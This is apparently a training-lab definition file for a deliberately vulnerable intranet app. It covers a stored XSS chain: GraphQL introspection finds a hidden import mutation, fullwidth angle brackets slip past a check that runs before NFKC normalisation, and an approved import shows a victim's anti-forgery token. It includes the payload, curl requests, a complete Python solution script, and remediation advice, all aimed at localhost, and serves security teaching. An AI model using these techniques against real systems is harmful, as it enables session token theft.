@@ -1,0 +1,267 @@
+id: graphql-ins-introspection-import
+order: 77
+title: A shout-out import only introspection shows
+category: graphql-api
+technique: stored
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: insane
+summary: Shout-outs from the old intranet were imported and approved by team leads. The import still exists in the API.
+description: |
+  The **Shout-outs** page shows new shout-outs and, below them, the ones brought over from the old intranet after a
+  team lead approved them. Nothing in the web client imports anything any more, and imported shout-outs were
+  checked for markup when they came in.
+
+  This is a chain: find how shout-outs get imported, get one past the check, get it approved and in front of Priya.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens Shout-outs solves the lab; the solution script prints it.
+application:
+  feature: Shout-outs (imported from the old intranet)
+  route: /shoutouts
+  method: introspection → GraphQL mutation importShoutouts → POST /shoutouts/imports/:id/approve (page, team lead) → GET /shoutouts
+vulnerable_input:
+  source: GraphQL mutation importShoutouts (found only by introspection)
+  name: items[].text (fullwidth ＜ ＞ folded by NFKC)
+output_context: HTML element content (server-rendered list of imported shout-outs)
+sink: shoutouts/index.ejs — <div class="imported-shoutout"><%- s.textHtml %></div> from importedShoutoutHtml() in src/routes/shoutouts.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-180
+    name: 'Incorrect Behavior Order: Validate Before Canonicalize'
+  - id: CWE-176
+    name: Improper Handling of Unicode Encoding
+learning_objectives:
+- Use introspection to find operations the web client never calls.
+- Beat a check that runs before Unicode normalisation.
+- Chain a GraphQL step with a page-only approval to reach a victim.
+prerequisites:
+- Completed "A deprecated input field found by introspection".
+- Completed a Very Hard GraphQL API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views Shout-outs (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/shoutouts$
+  victim_steps:
+  - login: victim
+  - goto: /shoutouts
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-ins-introspection-import). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-ins-introspection-import", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/graphql/workspace.js
+  - services/app/src/routes/shoutouts.js
+  region: lab:graphql-ins-introspection-import
+  vulnerable: importShoutouts refuses < and > in the text as sent, then normalises it to NFKC, which folds fullwidth ＜ and ＞ into < and >; the normalised text is stored. The Shout-outs page prints imported shout-outs as stored.
+  secure: The text is normalised first and the normalised text is checked; the page HTML-encodes imported shout-outs.
+  secure_reference: services/app/src/graphql/workspace.js and services/app/src/routes/shoutouts.js (#region lab:graphql-ins-introspection-import, secure branches)
+  data_flow:
+  - 'Way in: introspection of Mutation lists importShoutouts ("text is normalised to NFKC … a team lead approves an import on its review page")'
+  - 'Source: importShoutouts(items: [{author, text: "… ＜img src=x onerror=…＞"}]) → import id and reviewUrl'
+  - 'Filter: /[<>]/ on the text as sent — ＜ (U+FF1C) and ＞ (U+FF1E) are not < and >'
+  - 'Canonicalisation: text.normalize("NFKC") → <img src=x onerror=…>'
+  - 'Page step: a team lead opens /shoutouts/imports/:id and selects Approve (no API)'
+  - 'Sink: /shoutouts prints approved imported shout-outs raw; Priya opens it'
+  root_cause: |
+    Validation ran before canonicalisation, so the check saw different characters from the ones stored. A legacy
+    operation stayed in the schema after the client stopped using it.
+  remediation: |
+    Normalise first, validate the normalised value, and encode at output. Remove operations nobody uses, or give
+    them the same checks as the current ones; introspection shows them to everyone.
+hints:
+- The web client is not the whole API. Ask the schema what mutations it has.
+- The description of the import says what happens to the text after it is checked. Which characters become < and > then?
+- An import is shown only after a team lead approves it, on a page. Who leads your team?
+solution:
+  payload: Thanks for the palette work ＜img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)＞
+  walkthrough: |
+    1. **Way in.** (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) `{ __type(name: "Mutation") { fields { name description } } }` lists
+       `importShoutouts`: "Imports shout-outs from the old intranet export (1 to 20; text is normalised to NFKC). A
+       team lead approves an import on its review page before its shout-outs are shown."
+    2. **Key GraphQL step.** A text with `<` is refused (`Imported shout-outs must be plain text (no < or >).`). The
+       check runs before normalisation; NFKC folds fullwidth `＜` (U+FF1C) and `＞` (U+FF1E) into `<` and `>`:
+       `request.json`:
+       ```json
+       {
+        "query": "mutation I($items: [ShoutoutImportItem!]!) { importShoutouts(items: $items) { id status count reviewUrl } }",
+        "variables": {
+         "items": [
+          {
+           "author": "grace.adeyemi",
+           "text": "Thanks for the palette work ＜img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)＞",
+           "postedOn": "2025-11-20"
+          }
+         ]
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `{"id": "2", "status": "pending", "reviewUrl": "/shoutouts/imports/2"}`.
+    3. **Page step.** Alex leads Product Design: open `/shoutouts/imports/2` and select **Approve**
+       (`POST /shoutouts/imports/2/approve`); there is no API for it. Your own Shout-outs page now runs the image's
+       handler with your token.
+    4. **Victim.** Run the victim simulation: Priya opens Shout-outs and the dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A shout-out import only introspection shows: solution script.
+
+    Chain: introspection shows importShoutouts (the page never calls it) -> import a shout-out with fullwidth < and >,
+    which the check lets through and NFKC normalisation turns into markup -> approve the import on its review page ->
+    Priya opens Shout-outs; the script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'graphql-ins-introspection-import'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    IMPORT = 'mutation I($items: [ShoutoutImportItem!]!) { importShoutouts(items: $items) { id status count reviewUrl } }'
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Way in: the Mutation type has importShoutouts.')
+    print('  ', fields_of(alex, 'Mutation')['importShoutouts'])
+
+    step('2. < and > are refused; fullwidth ＜ and ＞ pass, and NFKC folds them into < and >.')
+    print('  ', gql(alex, IMPORT, {'items': [{'author': 'alex.rivera', 'text': '<b>Thanks</b>'}]})['errors'][0]['message'])
+    text = f'Thanks for the palette work ＜img src=x onerror={TOKEN_ALERT}＞'
+    out = gql(alex, IMPORT, {'items': [{'author': 'grace.adeyemi', 'text': text, 'postedOn': '2025-11-20'}]})['data']['importShoutouts']
+    print('  ', out)
+
+    step('3. Approve the import on its review page (team leads; Alex leads Product Design).')
+    alex.page(out['reviewUrl'])
+    _, url = alex.form(out['reviewUrl'] + '/approve', {})
+    print('  ', url)
+
+    step('4. Priya opens Shout-outs.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /shoutouts
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation I($items: [ShoutoutImportItem!]!) { importShoutouts(items: $items) { id status count reviewUrl } }'
+        variables:
+          items:
+          - author: grace.adeyemi
+            text: Thanks for the palette work ＜img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)＞
+            postedOn: '2025-11-20'
+  - goto: /shoutouts/imports/2
+  - post:
+      path: /shoutouts/imports/2/approve
+      form: {}
